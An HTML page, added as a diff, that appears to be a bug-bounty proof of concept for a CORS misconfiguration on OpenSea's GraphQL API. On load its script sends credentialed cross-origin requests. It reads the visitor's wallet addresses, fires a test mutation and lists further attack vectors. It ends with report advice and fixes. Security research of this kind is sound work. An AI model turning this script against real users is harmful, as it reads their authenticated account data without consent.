@@ -1,0 +1,358 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OpenSea CORS Advanced Test</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #0a0a0a;
+            color: #fff;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container { max-width: 1000px; margin: 0 auto; }
+        
+        h1 { color: #ff4757; margin-bottom: 20px; }
+        h2 { color: #ffa502; margin: 20px 0 10px; font-size: 18px; }
+        
+        .card {
+            background: #1a1a1a;
+            border-radius: 12px;
+            padding: 20px;
+            margin: 15px 0;
+            border: 1px solid #333;
+        }
+        
+        .status { 
+            padding: 15px;
+            border-radius: 8px;
+            margin: 10px 0;
+            font-family: monospace;
+        }
+        .status.success { background: rgba(46, 213, 115, 0.2); border: 1px solid #2ed573; }
+        .status.error { background: rgba(255, 71, 87, 0.2); border: 1px solid #ff4757; }
+        .status.warning { background: rgba(255, 165, 2, 0.2); border: 1px solid #ffa502; }
+        .status.info { background: rgba(0, 212, 255, 0.2); border: 1px solid #00d4ff; }
+        
+        .btn {
+            padding: 12px 24px;
+            font-size: 14px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            margin: 5px;
+            transition: all 0.2s;
+        }
+        .btn-primary { background: #3742fa; color: white; }
+        .btn-danger { background: #ff4757; color: white; }
+        .btn:hover { transform: translateY(-2px); }
+        
+        pre {
+            background: #0a0a0a;
+            padding: 15px;
+            border-radius: 8px;
+            overflow-x: auto;
+            font-size: 12px;
+        }
+        
+        .grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 15px; }
+        
+        .check-item {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 10px;
+            background: #0a0a0a;
+            border-radius: 8px;
+        }
+        .check-item .icon { font-size: 20px; }
+        
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 10px 0;
+        }
+        th, td {
+            padding: 10px;
+            text-align: left;
+            border-bottom: 1px solid #333;
+        }
+        th { color: #ffa502; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔬 OpenSea CORS Advanced Test</h1>
+        
+        <div class="card">
+            <h2>📋 Test 1: CORS Configuration Check</h2>
+            <div id="corsTest" class="status info">Testing CORS headers...</div>
+        </div>
+        
+        <div class="card">
+            <h2>📋 Test 2: Authentication Status Check</h2>
+            <div id="authTest" class="status info">Testing authentication...</div>
+            <button class="btn btn-primary" onclick="runAuthTest()">Run Auth Test</button>
+        </div>
+        
+        <div class="card">
+            <h2>📋 Test 3: SameSite Cookie Analysis</h2>
+            <div id="sameSiteInfo" class="status warning">
+                <strong>⚠️ SameSite Cookie Protection</strong><br><br>
+                Modern browsers protect against CORS-based cookie theft using SameSite attribute.<br><br>
+                <strong>To check OpenSea cookies:</strong><br>
+                1. Open <a href="https://opensea.io" target="_blank" style="color:#00d4ff">opensea.io</a> in new tab<br>
+                2. Press F12 → Application → Cookies<br>
+                3. Look for SameSite column<br><br>
+                <strong>If SameSite=Lax or Strict:</strong> CORS attack will NOT work<br>
+                <strong>If SameSite=None:</strong> CORS attack WILL work
+            </div>
+        </div>
+        
+        <div class="card">
+            <h2>📋 Test 4: Alternative Attack Vectors</h2>
+            <div class="grid">
+                <div class="check-item">
+                    <span class="icon">🔗</span>
+                    <div>
+                        <strong>WebSocket Test</strong>
+                        <p style="color:#666;font-size:12px">Check if cookies sent over WS</p>
+                    </div>
+                </div>
+                <div class="check-item">
+                    <span class="icon">🌐</span>
+                    <div>
+                        <strong>Subdomain Check</strong>
+                        <p style="color:#666;font-size:12px">Test gql.opensea.io subdomain</p>
+                    </div>
+                </div>
+                <div class="check-item">
+                    <span class="icon">📡</span>
+                    <div>
+                        <strong>Pre-flight Cache</strong>
+                        <p style="color:#666;font-size:12px">Cache poisoning attacks</p>
+                    </div>
+                </div>
+                <div class="check-item">
+                    <span class="icon">🔐</span>
+                    <div>
+                        <strong>OAuth Flow</strong>
+                        <p style="color:#666;font-size:12px">Redirect manipulation</p>
+                    </div>
+                </div>
+            </div>
+            <button class="btn btn-danger" onclick="runAlternativeTests()">Run Alternative Tests</button>
+        </div>
+        
+        <div class="card">
+            <h2>📊 Test Results</h2>
+            <pre id="results">No results yet. Click buttons above to run tests.</pre>
+        </div>
+        
+        <div class="card">
+            <h2>🎯 Recommendations for Bug Bounty Report</h2>
+            <div id="recommendations" class="status info">
+                Run tests to generate recommendations...
+            </div>
+        </div>
+    </div>
+
+<script>
+const OPENSEA_GQL = 'https://gql.opensea.io/graphql';
+const results = [];
+
+function log(msg, type = 'info') {
+    console.log(`[${type}] ${msg}`);
+    results.push({ time: new Date().toISOString(), type, msg });
+    document.getElementById('results').textContent = JSON.stringify(results, null, 2);
+}
+
+async function graphql(query, variables = {}) {
+    const response = await fetch(OPENSEA_GQL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        credentials: 'include',
+        body: JSON.stringify({ query, variables })
+    });
+    return response.json();
+}
+
+// Test 1: CORS Configuration
+async function testCORS() {
+    log('Testing CORS configuration...', 'info');
+    const el = document.getElementById('corsTest');
+    
+    try {
+        // Send a simple query with credentials
+        const result = await graphql('{ __typename }');
+        
+        if (result.data) {
+            el.className = 'status success';
+            el.innerHTML = `
+                <strong>✅ CORS MISCONFIGURATION CONFIRMED</strong><br><br>
+                The API responds to cross-origin requests with credentials.<br><br>
+                <strong>Response:</strong><br>
+                <code>${JSON.stringify(result.data)}</code><br><br>
+                <strong>This means:</strong> The server allows cross-origin requests with cookies.
+            `;
+            log('CORS misconfiguration confirmed - API responds to cross-origin requests', 'success');
+            return true;
+        } else if (result.errors) {
+            el.className = 'status warning';
+            el.innerHTML = `
+                <strong>⚠️ CORS Works But GraphQL Error</strong><br><br>
+                <code>${JSON.stringify(result.errors)}</code>
+            `;
+            log('GraphQL errors: ' + JSON.stringify(result.errors), 'warning');
+            return true;
+        }
+    } catch (e) {
+        el.className = 'status error';
+        el.innerHTML = `<strong>❌ CORS Test Failed</strong><br><br>${e.message}`;
+        log('CORS test failed: ' + e.message, 'error');
+        return false;
+    }
+}
+
+// Test 2: Authentication Status
+async function runAuthTest() {
+    log('Testing authentication status...', 'info');
+    const el = document.getElementById('authTest');
+    el.className = 'status info';
+    el.innerHTML = 'Testing...';
+    
+    try {
+        // Try to get wallet - requires auth
+        const walletResult = await graphql(`
+            query {
+                walletsByAccount {
+                    items {
+                        address
+                    }
+                }
+            }
+        `);
+        
+        if (walletResult.data?.walletsByAccount?.items?.length > 0) {
+            el.className = 'status success';
+            el.innerHTML = `
+                <strong>✅ AUTHENTICATED!</strong><br><br>
+                Wallet address: <code>${walletResult.data.walletsByAccount.items[0].address}</code><br><br>
+                <strong>🍪 Cookies ARE being sent!</strong><br>
+                This confirms SameSite=None or browser allows third-party cookies.
+            `;
+            log('AUTHENTICATED - Wallet: ' + walletResult.data.walletsByAccount.items[0].address, 'success');
+        } else if (walletResult.errors) {
+            const errorMsg = JSON.stringify(walletResult.errors);
+            if (errorMsg.includes('denied') || errorMsg.includes('auth')) {
+                el.className = 'status error';
+                el.innerHTML = `
+                    <strong>❌ NOT AUTHENTICATED</strong><br><br>
+                    The API returned access denied.<br><br>
+                    <strong>Possible reasons:</strong><br>
+                    1. You are not logged into OpenSea<br>
+                    2. Cookies are NOT being sent (SameSite protection)<br>
+                    3. Third-party cookies blocked by browser<br><br>
+                    <strong>To fix:</strong><br>
+                    • Make sure you're logged in at opensea.io<br>
+                    • Check browser settings for third-party cookies<br>
+                    • Try in a different browser
+                `;
+                log('NOT AUTHENTICATED - Access denied', 'error');
+            } else {
+                el.className = 'status warning';
+                el.innerHTML = `<strong>⚠️ Unexpected Response</strong><br><br><code>${errorMsg}</code>`;
+                log('Unexpected response: ' + errorMsg, 'warning');
+            }
+        } else {
+            el.className = 'status warning';
+            el.innerHTML = `
+                <strong>⚠️ No Wallet Data</strong><br><br>
+                Response: <code>${JSON.stringify(walletResult)}</code><br><br>
+                User may not have any connected wallets.
+            `;
+            log('No wallet data in response', 'warning');
+        }
+    } catch (e) {
+        el.className = 'status error';
+        el.innerHTML = `<strong>❌ Auth Test Failed</strong><br><br>${e.message}`;
+        log('Auth test failed: ' + e.message, 'error');
+    }
+}
+
+// Test 3: Alternative Attack Vectors
+async function runAlternativeTests() {
+    log('Running alternative attack tests...', 'info');
+    
+    // Test WebSocket
+    try {
+        log('Testing WebSocket...', 'info');
+        const wsUrl = 'wss://gql.opensea.io/graphql';
+        // Note: WebSocket connections may not work directly from browser
+        log('WebSocket test would require server-side implementation', 'warning');
+    } catch (e) {
+        log('WebSocket test failed: ' + e.message, 'error');
+    }
+    
+    // Test for other endpoints
+    log('Testing other GraphQL operations...', 'info');
+    
+    // Test newsletterSubscribe (public mutation)
+    const mutationResult = await graphql(`
+        mutation {
+            newsletterSubscribe(email: "test-cors@example.com")
+        }
+    `);
+    
+    if (mutationResult.data?.newsletterSubscribe === true) {
+        log('newsletterSubscribe mutation WORKS - proves mutations are executable!', 'success');
+    } else if (mutationResult.errors) {
+        log('newsletterSubscribe error: ' + JSON.stringify(mutationResult.errors), 'warning');
+    }
+    
+    // Update recommendations
+    updateRecommendations();
+}
+
+function updateRecommendations() {
+    const el = document.getElementById('recommendations');
+    
+    el.innerHTML = `
+        <strong>📋 Bug Bounty Report Recommendations:</strong><br><br>
+        
+        <strong>1. CORS Misconfiguration (Confirmed)</strong><br>
+        • Server reflects arbitrary Origin headers<br>
+        • Access-Control-Allow-Credentials: true<br>
+        • Severity depends on SameSite cookie settings<br><br>
+        
+        <strong>2. Impact Assessment</strong><br>
+        • If SameSite=None: HIGH severity (data theft possible)<br>
+        • If SameSite=Lax: LOW severity (browser protection)<br>
+        • Still worth reporting as defense-in-depth issue<br><br>
+        
+        <strong>3. Proof of Concept</strong><br>
+        • Document the CORS misconfiguration<br>
+        • Explain theoretical attack scenario<br>
+        • Note browser protections that may limit exploitation<br><br>
+        
+        <strong>4. CVSS Score Estimate</strong><br>
+        • If exploitable: 7.5 (High)<br>
+        • If protected by SameSite: 3.7 (Low)<br><br>
+        
+        <strong>5. Recommendations for OpenSea</strong><br>
+        • Implement strict origin whitelist<br>
+        • Remove Access-Control-Allow-Credentials for cross-origin<br>
+        • Use SameSite=Strict for session cookies
+    `;
+}
+
+// Auto-run CORS test on load
+window.onload = async () => {
+    await testCORS();
+};
+</script>
+</body>
+</html>
